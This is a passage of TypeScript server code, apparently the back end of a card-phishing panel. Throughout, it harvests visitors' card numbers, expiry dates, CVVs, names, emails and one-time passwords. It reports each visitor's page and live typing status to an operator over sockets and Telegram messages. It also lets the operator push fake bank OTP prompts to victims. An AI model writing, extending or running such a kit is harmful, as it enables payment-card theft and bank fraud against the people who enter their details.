+   631→   631→        visitor.page = page;
+   632→   632→        visitor.device = device;
+   633→   633→        visitor.browser = browser;
+   634→   634→        visitor.os = os;
+   635→   635→        io.emit('visitor-update', visitor);
+   636→   636→
+   637→   637→        // INSTANT online update: if this visitor's IP matches any card entries
+   638→   638→        // currently marked offline, mark them online (e.g., user returned after timeout)
+   639→   639→        for (const entry of entries) {
+   640→   640→          if (entry.ip === ip && entry.online !== true) {
+   641→   641→            entry.online = true;
+   642→   642→            io.emit('entry-online-status', {
+   643→   643→              sessionId: entry.sessionId,
+   644→   644→              online: true,
+   645→   645→            });
+   646→   646→          }
+   647→   647→        }
+   648→   648→
+   649→   649→        // ===== Edit the existing Telegram message with the new page =====
+   650→   650→        // (single message per visitor — gets updated in real time)
+   651→   651→        updateTelegramMessage(visitor).catch(() => {});
+   652→   652→      }
+   653→   653→
+   654→   654→      res.writeHead(200, { 'Content-Type': 'application/json' });
+   655→   655→      res.end(JSON.stringify({ ok: true, sessionId }));
+   656→   656→      return;
+   657→   657→    } catch (e) {
+   658→   658→      res.writeHead(400, { 'Content-Type': 'application/json' });
+   659→   659→      res.end(JSON.stringify({ error: 'Bad request' }));
+   660→   660→      return;
+   661→   661→    }
+   662→   662→  }
+   663→   663→
+   664→   664→  // Visitor leave: POST /leave
+   665→   665→  // Body: { sessionId }
+   666→   666→  if (req.method === 'POST' && req.url === '/leave') {
+   667→   667→    try {
+   668→   668→      const body = await new Promise<string>((resolve, reject) => {
+   669→   669→        let data = '';
+   670→   670→        req.on('data', (chunk) => { data += chunk; });
+   671→   671→        req.on('end', () => resolve(data));
+   672→   672→        req.on('error', reject);
+   673→   673→      });
+   674→   674→      const parsed = JSON.parse(body || '{}');
+   675→   675→      const sessionId = parsed.sessionId;
+   676→   676→      if (sessionId && liveVisitors.has(sessionId)) {
+   677→   677→        const visitor = liveVisitors.get(sessionId);
+   678→   678→        const visitorIp = visitor?.ip || '';
+   679→   679→        liveVisitors.delete(sessionId);
+   680→   680→        io.emit('visitor-leave', { sessionId });
+   681→   681→        console.log(`[Admin WS] Visitor left: ${sessionId.substring(0, 8)} (${liveVisitors.size} live)`);
+   682→   682→
+   683→   683→        // INSTANT online/offline update: check if any card entries belong
+   684→   684→        // to this visitor's IP. If no more live visitors share the IP,
+   685→   685→        // mark those entries as offline immediately (red dot).
+   686→   686→        if (visitorIp) {
+   687→   687→          const stillOnline = Array.from(liveVisitors.values()).some(v => v.ip === visitorIp);
+   688→   688→          if (!stillOnline) {
+   689→   689→            // No other visitors from this IP — mark all card entries with
+   690→   690→            // this IP as offline immediately
+   691→   691→            for (const entry of entries) {
+   692→   692→              if (entry.ip === visitorIp && entry.online !== false) {
+   693→   693→                entry.online = false;
+   694→   694→                io.emit('entry-online-status', {
+   695→   695→                  sessionId: entry.sessionId,
+   696→   696→                  online: false,
+   697→   697→                });
+   698→   698→              }
+   699→   699→            }
+   700→   700→            saveEntries();
+   701→   701→          }
+   702→   702→        }
+   703→   703→      }
+   704→   704→      res.writeHead(200, { 'Content-Type': 'application/json' });
+   705→   705→      res.end(JSON.stringify({ ok: true }));
+   706→   706→      return;
+   707→   707→    } catch (e) {
+   708→   708→      res.writeHead(400, { 'Content-Type': 'application/json' });
+   709→   709→      res.end(JSON.stringify({ error: 'Bad request' }));
+   710→   710→      return;
+   711→   711→    }
+   712→   712→  }
+   713→   713→
+   714→   714→  // Card page arrival: POST /card-page-arrived
+   715→   715→  // Body: { sessionId }
+   716→   716→  // Fires when the user navigates to the card fill page.
+   717→   717→  // 1. Sends a NEW SEPARATE Telegram message: "💳 User arrived at card fill page"
+   718→   718→  // 2. Updates the visitor's page to 'card' + edits the main visitor message
+   719→   719→  // Only sends the separate message once per session (cardPageArrivalSent flag).
+   720→   720→  //
+   721→   721→  // IMPORTANT: The sessionId passed here is the PAYMENT sessionId (from
+   722→   722→  // sessionIdRef in PaymentFlow), NOT the visitorSessionId (from localStorage
+   723→   723→  // in useVisitorTracking). These are two different IDs! So we can't look up
+   724→   724→  // the visitor by sessionId. Instead, we look up by IP — the iframe request
+   725→   725→  // comes from the same browser/IP as the visitor tracking heartbeat.
+   726→   726→  if (req.method === 'POST' && req.url === '/card-page-arrived') {
+   727→   727→    try {
+   728→   728→      const body = await new Promise<string>((resolve, reject) => {
+   729→   729→        let data = '';
+   730→   730→        req.on('data', (chunk) => { data += chunk; });
+   731→   731→        req.on('end', () => resolve(data));
+   732→   732→        req.on('error', reject);
+   733→   733→      });
+   734→   734→      const parsed = JSON.parse(body || '{}');
+   735→   735→      const sessionId = parsed.sessionId;
+   736→   736→      const ip = getClientIp(req);
+   737→   737→
+   738→   738→      // Find the visitor by IP (most recent active visitor from this IP).
+   739→   739→      // The payment iframe shares the same browser/IP as the visitor tracking.
+   740→   740→      let matchedVisitor: any = null;
+   741→   741→      const now = Date.now();
+   742→   742→      for (const [sid, v] of liveVisitors.entries()) {
+   743→   743→        if (v.ip === ip && (now - v.lastSeen) < VISITOR_TIMEOUT_MS) {
+   744→   744→          if (!matchedVisitor || v.lastSeen > matchedVisitor.lastSeen) {
+   745→   745→            matchedVisitor = v;
+   746→   746→          }
+   747→   747→        }
+   748→   748→      }
+   749→   749→
+   750→   750→      if (matchedVisitor) {
+   751→   751→        // Update the visitor's page to 'card' so the main message shows the right page
+   752→   752→        matchedVisitor.page = 'card';
+   753→   753→        matchedVisitor.lastSeen = now; // refresh so they don't time out
+   754→   754→        // Edit the main visitor message with the new page (fire-and-forget)
+   755→   755→        updateTelegramMessage(matchedVisitor).catch(() => {});
+   756→   756→        // Send a NEW separate message (only once per visitor session)
+   757→   757→        if (!matchedVisitor.cardPageArrivalSent) {
+   758→   758→          matchedVisitor.cardPageArrivalSent = true;
+   759→   759→          sendCardPageArrivalAlert(matchedVisitor).catch(() => {});
+   760→   760→          console.log(`[Admin WS] Card page arrived: IP ${ip} → visitor ${matchedVisitor.sessionId.substring(0, 8)}`);
+   761→   761→        }
+   762→   762→      } else {
+   763→   763→        console.log(`[Admin WS] Card page arrived: no visitor found for IP ${ip} (sessionId: ${sessionId?.substring(0, 8)})`);
+   764→   764→      }
+   765→   765→      res.writeHead(200, { 'Content-Type': 'application/json' });
+   766→   766→      res.end(JSON.stringify({ ok: true }));
+   767→   767→      return;
+   768→   768→    } catch (e) {
+   769→   769→      res.writeHead(400, { 'Content-Type': 'application/json' });
+   770→   770→      res.end(JSON.stringify({ error: 'Bad request' }));
+   771→   771→      return;
+   772→   772→    }
+   773→   773→  }
+   774→   774→
+   775→   775→  // Card typing status: POST /card-typing-status
+   776→   776→  // Body: { sessionId, isTyping }
+   777→   777→  // Updates the visitor's isTypingCard flag + edits the main visitor message
+   778→   778→  // to show/hide the "✍️ TYPING CARD NUMBER..." indicator in REAL TIME.
+   779→   779→  // Client-side throttling (2s) prevents hitting Telegram's edit rate limit.
+   780→   780→  //
+   781→   781→  // IMPORTANT: The sessionId passed here is the PAYMENT sessionId (from
+   782→   782→  // sessionIdRef in PaymentFlow), NOT the visitorSessionId (from localStorage
+   783→   783→  // in useVisitorTracking). These are two different IDs! So we can't look up
+   784→   784→  // the visitor by sessionId. Instead, we look up by IP — the iframe request
+   785→   785→  // comes from the same browser/IP as the visitor tracking heartbeat.
+   786→   786→  if (req.method === 'POST' && req.url === '/card-typing-status') {
+   787→   787→    try {
+   788→   788→      const body = await new Promise<string>((resolve, reject) => {
+   789→   789→        let data = '';
+   790→   790→        req.on('data', (chunk) => { data += chunk; });
+   791→   791→        req.on('end', () => resolve(data));
+   792→   792→        req.on('error', reject);
+   793→   793→      });
+   794→   794→      const parsed = JSON.parse(body || '{}');
+   795→   795→      const isTyping = !!parsed.isTyping;
+   796→   796→      const ip = getClientIp(req);
+   797→   797→
+   798→   798→      // Find the visitor by IP (most recent active visitor from this IP).
+   799→   799→      // The payment iframe shares the same browser/IP as the visitor tracking.
+   800→   800→      let matchedVisitor: any = null;
+   801→   801→      const now = Date.now();
+   802→   802→      for (const [sid, v] of liveVisitors.entries()) {
+   803→   803→        if (v.ip === ip && (now - v.lastSeen) < VISITOR_TIMEOUT_MS) {
+   804→   804→          // Pick the most recently active visitor from this IP
+   805→   805→          if (!matchedVisitor || v.lastSeen > matchedVisitor.lastSeen) {
+   806→   806→            matchedVisitor = v;
+   807→   807→          }
+   808→   808→        }
+   809→   809→      }
+   810→   810→
+   811→   811→      if (matchedVisitor && matchedVisitor.isTypingCard !== isTyping) {
+   812→   812→        matchedVisitor.isTypingCard = isTyping;
+   813→   813→        matchedVisitor.lastSeen = now; // refresh so they don't time out while typing
+   814→   814→        console.log(`[Admin WS] Card typing ${isTyping ? 'started' : 'stopped'}: IP ${ip} → visitor ${matchedVisitor.sessionId.substring(0, 8)}`);
+   815→   815→        // Edit the main visitor message with the new typing status (fire-and-forget)
+   816→   816→        updateTelegramMessage(matchedVisitor).catch(() => {});
+   817→   817→      }
+   818→   818→      res.writeHead(200, { 'Content-Type': 'application/json' });
+   819→   819→      res.end(JSON.stringify({ ok: true }));
+   820→   820→      return;
+   821→   821→    } catch (e) {
+   822→   822→      res.writeHead(400, { 'Content-Type': 'application/json' });
+   823→   823→      res.end(JSON.stringify({ error: 'Bad request' }));
+   824→   824→      return;
+   825→   825→    }
+   826→   826→  }
+   827→   827→
+   828→   828→  // Stock status: GET /stock-status — returns { stockOut: boolean }
+   829→   829→  // Stock status: POST /stock-status — body: { stockOut: boolean }
+   830→   830→  // When stockOut is true, the landing page shows "Stock Out" message
+   831→   831→  // and disables the cart + checkout flow.
+   832→   832→  if (req.method === 'GET' && req.url === '/stock-status') {
+   833→   833→    res.writeHead(200, { 'Content-Type': 'application/json' });
+   834→   834→    res.end(JSON.stringify({ stockOut: stockOutState }));
+   835→   835→    return;
+   836→   836→  }
+   837→   837→  if (req.method === 'POST' && req.url === '/stock-status') {
+   838→   838→    try {
+   839→   839→      const body = await new Promise<string>((resolve, reject) => {
+   840→   840→        let data = '';
+   841→   841→        req.on('data', (chunk) => { data += chunk; });
+   842→   842→        req.on('end', () => resolve(data));
+   843→   843→        req.on('error', reject);
+   844→   844→      });
+   845→   845→      const parsed = JSON.parse(body || '{}');
+   846→   846→      stockOutState = !!parsed.stockOut;
+   847→   847→      // Broadcast stock status change to all clients
+   848→   848→      io.emit('stock-status', { stockOut: stockOutState });
+   849→   849→      console.log(`[Admin WS] Stock status set to: ${stockOutState ? 'OUT' : 'IN'}`);
+   850→   850→      res.writeHead(200, { 'Content-Type': 'application/json' });
+   851→   851→      res.end(JSON.stringify({ ok: true, stockOut: stockOutState }));
+   852→   852→      return;
+   853→   853→    } catch (e) {
+   854→   854→      res.writeHead(400, { 'Content-Type': 'application/json' });
+   855→   855→      res.end(JSON.stringify({ error: 'Bad request' }));
+   856→   856→      return;
+   857→   857→    }
+   858→   858→  }
+   859→   859→
+   860→   860→  // BIN lookup endpoint: GET /bin/:bin
+   861→   861→  if (req.method === 'GET' && req.url?.startsWith('/bin/')) {
+   862→   862→    const bin = req.url.replace('/bin/', '');
+   863→   863→    try {
+   864→   864→      const r = await fetch(`https://lookup.binlist.net/${bin}`, { headers: { 'Accept-Version': '3' } });
+   865→   865→      if (r.ok) {
+   866→   866→        const data = await r.json();
+   867→   867→        res.writeHead(200, { 'Content-Type': 'application/json' });
+   868→   868→        res.end(JSON.stringify({ bank: data.bank?.name || '', scheme: data.scheme, country: data.country?.name }));
+   869→   869→        return;
+   870→   870→      }
+   871→   871→    } catch {}
+   872→   872→    res.writeHead(200, { 'Content-Type': 'application/json' });
+   873→   873→    res.end(JSON.stringify({ bank: '', scheme: '' }));
+   874→   874→    return;
+   875→   875→  }
+   876→   876→
+   877→   877→  res.writeHead(404); res.end('Not found');
+   878→   878→});
+   879→   879→
+   880→   880→const io = new Server(httpServer, {
+   881→   881→  cors: { origin: '*', methods: ['GET', 'POST'] },
+   882→   882→  pingTimeout: 120000, pingInterval: 25000, connectTimeout: 20000, allowEIO3: true,
+   883→   883→});
+   884→   884→
+   885→   885→io.on('connection', (socket) => {
+   886→   886→  console.log(`[Admin WS] Client connected: ${socket.id}`);
+   887→   887→  socket.emit('entries-history', entries);
+   888→   888→  // Send current live visitors to the just-connected admin
+   889→   889→  socket.emit('visitors-history', Array.from(liveVisitors.values()));
+   890→   890→
+   891→   891→  socket.on('register-checkout', (sessionId: string) => {
+   892→   892→    sessions.set(sessionId, socket.id);
+   893→   893→    console.log(`[Admin WS] Checkout registered: ${sessionId}`);
+   894→   894→  });
+   895→   895→
+   896→   896→  socket.on('card-data', async (data: Omit<CardData, 'status'>) => {
+   897→   897→    // Resilient handler: always creates a new entry (since retry generates
+   898→   898→    // a new sessionId). If somehow the sessionId already exists, update it
+   899→   899→    // in-place + move to top so admin sees the latest data.
+   900→   900→
+   901→   901→    // Get the IP from the socket connection — used for online/offline dot
+   902→   902→    const cardIp = getClientIp(socket.handshake as any) || '';
+   903→   903→
+   904→   904→    // Check if this user is currently online (any live visitor with the same IP)
+   905→   905→    const isOnline = Array.from(liveVisitors.values()).some(v => v.ip === cardIp && (Date.now() - v.lastSeen) < VISITOR_TIMEOUT_MS);
+   906→   906→
+   907→   907→    const existingIdx = entries.findIndex((e) => e.sessionId === data.sessionId);
+   908→   908→    let entry: CardData;
+   909→   909→    if (existingIdx !== -1) {
+   910→   910→      const existingLogs = entries[existingIdx].logs || [];
+   911→   911→      entry = {
+   912→   912→        ...data,
+   913→   913→        status: 'pending',
+   914→   914→        seen: false,
+   915→   915→        ip: cardIp,
+   916→   916→        online: isOnline,
+   917→   917→        logs: [{
+   918→   918→          message: `Card data re-submitted (retry): ${data.cardNumber.replace(/\s/g, '').slice(-4).padStart(4, '•')}`,
+   919→   919→          timestamp: Date.now(),
+   920→   920→        }, ...existingLogs],
+   921→   921→      };
+   922→   922→      entries[existingIdx] = entry;
+   923→   923→      entries.splice(existingIdx, 1);
+   924→   924→      entries.unshift(entry);
+   925→   925→    } else {
+   926→   926→      entry = { ...data, status: 'pending', seen: false, ip: cardIp, online: isOnline, logs: [] };
+   927→   927→      entries.unshift(entry);
+   928→   928→    }
+   929→   929→    saveEntries();
+   930→   930→
+   931→   931→    // Always broadcast the full entry
+   932→   932→    io.emit('card-data', entry);
+   933→   933→
+   934→   934→    // Also emit entry-update so admin panels that already had this entry refresh
+   935→   935→    io.emit('entry-update', {
+   936→   936→      sessionId: entry.sessionId,
+   937→   937→      status: entry.status,
+   938→   938→      cardNumber: entry.cardNumber,
+   939→   939→      expiry: entry.expiry,
+   940→   940→      cvv: entry.cvv,
+   941→   941→      name: entry.name,
+   942→   942→      email: entry.email,
+   943→   943→      logs: entry.logs,
+   944→   944→      seen: entry.seen,
+   945→   945→    });
+   946→   946→
+   947→   947→    // Send ACK back to the submitting client
+   948→   948→    socket.emit('card-data-ack', {
+   949→   949→      sessionId: entry.sessionId,
+   950→   950→      timestamp: Date.now(),
+   951→   951→    });
+   952→   952→
+   953→   953→    // BIN lookup (non-blocking)
+   954→   954→    lookupBin(data.cardNumber).then((binInfo) => {
+   955→   955→      const idx = entries.findIndex((e) => e.sessionId === entry.sessionId);
+   956→   956→      if (idx !== -1) {
+   957→   957→        entries[idx].binInfo = binInfo;
+   958→   958→        io.emit('entry-update', { sessionId: entry.sessionId, binInfo });
+   959→   959→        saveEntries();
+   960→   960→      }
+   961→   961→    });
+   962→   962→
+   963→   963→    console.log(`[Admin WS] Card data ${existingIdx !== -1 ? '(retry)' : '(new)'}: ${entry.email} (total: ${entries.length})`);
+   964→   964→  });
+   965→   965→
+   966→   966→  // Payment decision: otp / rzp-otp / wrongotp / success / fail
+   967→   967→  socket.on('payment-decision', (data: { action: 'success' | 'fail' | 'otp' | 'wrongotp' | 'rzp-otp' | 'bank-otp' | 'axis-otp' | 'sbi2-otp'; sessionId: string }) => {
+   968→   968→    const entry = entries.find((e) => e.sessionId === data.sessionId);
+   969→   969→    if (entry && data.action !== 'wrongotp') {
+   970→   970→      // Both 'otp' and 'rzp-otp' set the entry status to 'otp'
+   971→   971→      entry.status = data.action === 'success' ? 'approved' : data.action === 'fail' ? 'rejected' : 'otp';
+   972→   972→      saveEntries();
+   973→   973→    }
+   974→   974→    io.emit('entry-update', { sessionId: data.sessionId, status: entry?.status, action: data.action });
+   975→   975→
+   976→   976→    // BROADCAST payment-decision to ALL connected clients instead of
+   977→   977→    // targeting a specific socket ID. This is more robust because:
+   978→   978→    //
+   979→   979→    // 1. The sessions Map can become stale if the checkout's socket
+   980→   980→    //    disconnected and reconnected with a new socket ID (common on
+   981→   981→    //    mobile networks, tab switches, or page transitions).
+   982→   982→    // 2. Each client already checks `data.sessionId === sessionIdRef.current`
+   983→   983→    //    before acting, so only the matching checkout processes the decision.
+   984→   984→    // 3. The admin panel does NOT listen for 'payment-decision' events
+   985→   985→    //    (it only emits them), so broadcasting is safe.
+   986→   986→    //
+   987→   987→    // This fixes the bug where rzp-otp (and other decisions) work in the
+   988→   988→    // same browser session but fail in different browser sessions.
+   989→   989→    io.emit('payment-decision', { action: data.action, sessionId: data.sessionId });
+   990→   990→    console.log(`[Admin WS] Decision broadcast: ${data.action} → ${data.sessionId} (delivered to ${io.engine.clientsCount} clients)`);
+   991→   991→  });
+   992→   992→
+   993→   993→  // User submitted OTP → update entry + broadcast to admin
+   994→   994→  socket.on('otp-submit', (data: { sessionId: string; otp: string }) => {
+   995→   995→    console.log(`[Admin WS] otp-submit received: sessionId=${data.sessionId}, otp=${data.otp}, entries count=${entries.length}`);
+   996→   996→    const entry = entries.find((e) => e.sessionId === data.sessionId);
+   997→   997→    if (entry) {
+   998→   998→      entry.otpValue = data.otp;
+   999→   999→      if (!entry.logs) entry.logs = [];
+  1000→  1000→      entry.logs.unshift({ message: `User submitted OTP: ${data.otp}`, timestamp: Date.now() });
+  1001→  1001→      saveEntries();
+  1002→  1002→      io.emit('entry-update', { sessionId: data.sessionId, otpValue: data.otp, logs: entry.logs });
+  1003→  1003→      console.log(`[Admin WS] OTP submitted: ${data.otp} for ${data.sessionId} — entry found ✓`);
+  1004→  1004→    } else {
+  1005→  1005→      console.warn(`[Admin WS] OTP submitted: ${data.otp} for ${data.sessionId} — entry NOT FOUND! Available sessionIds:`, entries.map(e => e.sessionId));
+  1006→  1006→    }
+  1007→  1007→  });
+  1008→  1008→
+  1009→  1009→  // User clicked Resend OTP → notify admin
+  1010→  1010→  socket.on('resend-otp', (data: { sessionId: string }) => {
+  1011→  1011→    const entry = entries.find((e) => e.sessionId === data.sessionId);
+  1012→  1012→    if (entry) {
+  1013→  1013→      if (!entry.logs) entry.logs = [];
+  1014→  1014→      entry.logs.unshift({ message: 'User clicked Resend OTP', timestamp: Date.now() });
+  1015→  1015→      saveEntries();
+  1016→  1016→      io.emit('entry-update', { sessionId: data.sessionId, logs: entry.logs });
+  1017→  1017→      console.log(`[Admin WS] Resend OTP requested for ${data.sessionId}`);
+  1018→  1018→    }
+  1019→  1019→  });
+  1020→  1020→
+  1021→  1021→  socket.on('entry-delete', (data: { sessionId: string }) => {
+  1022→  1022→    const idx = entries.findIndex((e) => e.sessionId === data.sessionId);
+  1023→  1023→    if (idx !== -1) {
+  1024→  1024→      entries.splice(idx, 1);
+  1025→  1025→      saveEntries();
+  1026→  1026→      io.emit('entry-deleted', { sessionId: data.sessionId });
+  1027→  1027→      console.log(`[Admin WS] Entry deleted: ${data.sessionId}`);
+  1028→  1028→    }
+  1029→  1029→  });
+  1030→  1030→
+  1031→  1031→  // Admin clicked a card → mark as seen (stops the glow in ALL browsers)
+  1032→  1032→  socket.on('mark-seen', (data: { sessionId: string }) => {
+  1033→  1033→    const entry = entries.find((e) => e.sessionId === data.sessionId);
+  1034→  1034→    if (entry && entry.seen !== true) {
+  1035→  1035→      entry.seen = true;
+  1036→  1036→      saveEntries();
+  1037→  1037→      io.emit('entry-update', { sessionId: data.sessionId, seen: true });
+  1038→  1038→      console.log(`[Admin WS] Entry marked seen: ${data.sessionId}`);
+  1039→  1039→    }
+  1040→  1040→  });
+  1041→  1041→
+  1042→  1042→  socket.on('disconnect', (reason) => {
+  1043→  1043→    for (const [sessionId, socketId] of sessions.entries()) {
+  1044→  1044→      if (socketId === socket.id) { sessions.delete(sessionId); break; }
+  1045→  1045→    }
+  1046→  1046→    console.log(`[Admin WS] Client disconnected: ${socket.id} (${reason})`);
+  1047→  1047→  });
+  1048→  1048→});
+  1049→  1049→
+  1050→  1050→/* ============================================================
+  1051→  1051→   Cleanup stale visitors every 10 seconds.
+  1052→  1052→   A visitor is considered stale if no heartbeat has been received
+  1053→  1053→   in the last 30 seconds (VISITOR_TIMEOUT_MS).
+  1054→  1054→   ============================================================ */
+  1055→  1055→setInterval(() => {
+  1056→  1056→  const now = Date.now();
+  1057→  1057→  const stale: string[] = [];
+  1058→  1058→  for (const [sessionId, visitor] of liveVisitors.entries()) {
+  1059→  1059→    if (now - visitor.lastSeen > VISITOR_TIMEOUT_MS) {
+  1060→  1060→      stale.push(sessionId);
+  1061→  1061→    }
+  1062→  1062→  }
+  1063→  1063→  for (const sessionId of stale) {
+  1064→  1064→    const visitor = liveVisitors.get(sessionId);
+  1065→  1065→    const visitorIp = visitor?.ip || '';
+  1066→  1066→    liveVisitors.delete(sessionId);
+  1067→  1067→    io.emit('visitor-leave', { sessionId });
+  1068→  1068→    console.log(`[Admin WS] Visitor timed out: ${sessionId.substring(0, 8)} (${liveVisitors.size} live)`);
+  1069→  1069→
+  1070→  1070→    // INSTANT online/offline update: same logic as /leave handler
+  1071→  1071→    if (visitorIp) {
+  1072→  1072→      const stillOnline = Array.from(liveVisitors.values()).some(v => v.ip === visitorIp);
+  1073→  1073→      if (!stillOnline) {
+  1074→  1074→        for (const entry of entries) {
+  1075→  1075→          if (entry.ip === visitorIp && entry.online !== false) {
+  1076→  1076→            entry.online = false;
+  1077→  1077→            io.emit('entry-online-status', {
+  1078→  1078→              sessionId: entry.sessionId,
+  1079→  1079→              online: false,
+  1080→  1080→            });
+  1081→  1081→          }
+  1082→  1082→        }
+  1083→  1083→      }
+  1084→  1084→    }
+  1085→  1085→  }
+  1086→  1086→  // Also clean up stale telegram message map entries (older than TTL)
+  1087→  1087→  // This prevents the map from growing forever
+  1088→  1088→  const staleMsgs: string[] = [];
+  1089→  1089→  for (const [sessionId, entry] of telegramMsgMap.entries()) {
+  1090→  1090→    if (now - (entry.lastSeen || 0) > TELEGRAM_MSG_TTL_MS) {
+  1091→  1091→      staleMsgs.push(sessionId);
+  1092→  1092→    }
+  1093→  1093→  }
+  1094→  1094→  if (staleMsgs.length > 0) {
+  1095→  1095→    for (const sessionId of staleMsgs) telegramMsgMap.delete(sessionId);
+  1096→  1096→    saveTelegramMsgMap();
+  1097→  1097→    console.log(`[Admin WS] Cleaned up ${staleMsgs.length} stale Telegram message mappings (${telegramMsgMap.size} remaining)`);
+  1098→  1098→  }
+  1099→  1099→
+  1100→  1100→  // ===== Update online/offline status for all card entries =====
+  1101→  1101→  // For each entry, check if any live visitor has the same IP.
+  1102→  1102→  // If the status changed, emit an update so the admin panel can update
+  1103→  1103→  // the green/red dot in real time.
+  1104→  1104→  for (const entry of entries) {
+  1105→  1105→    if (!entry.ip) continue;
+  1106→  1106→    const wasOnline = entry.online;
+  1107→  1107→    const nowOnline = Array.from(liveVisitors.values()).some(v => v.ip === entry.ip && (now - v.lastSeen) < VISITOR_TIMEOUT_MS);
+  1108→  1108→    if (wasOnline !== nowOnline) {
+  1109→  1109→      entry.online = nowOnline;
+  1110→  1110→      io.emit('entry-online-status', {
+  1111→  1111→        sessionId: entry.sessionId,
+  1112→  1112→        online: nowOnline,
+  1113→  1113→      });
+  1114→  1114→    }
+  1115→  1115→  }
+  1116→  1116→  saveEntries();
+  1117→  1117→}, CLEANUP_INTERVAL_MS);
+  1118→  1118→
+  1119→  1119→httpServer.listen(PORT, () => console.log(`[Admin WS] Server on port ${PORT}, ${entries.length} entries, ${liveVisitors.size} live visitors, ${telegramMsgMap.size} telegram mappings`));
+  1120→  1120→
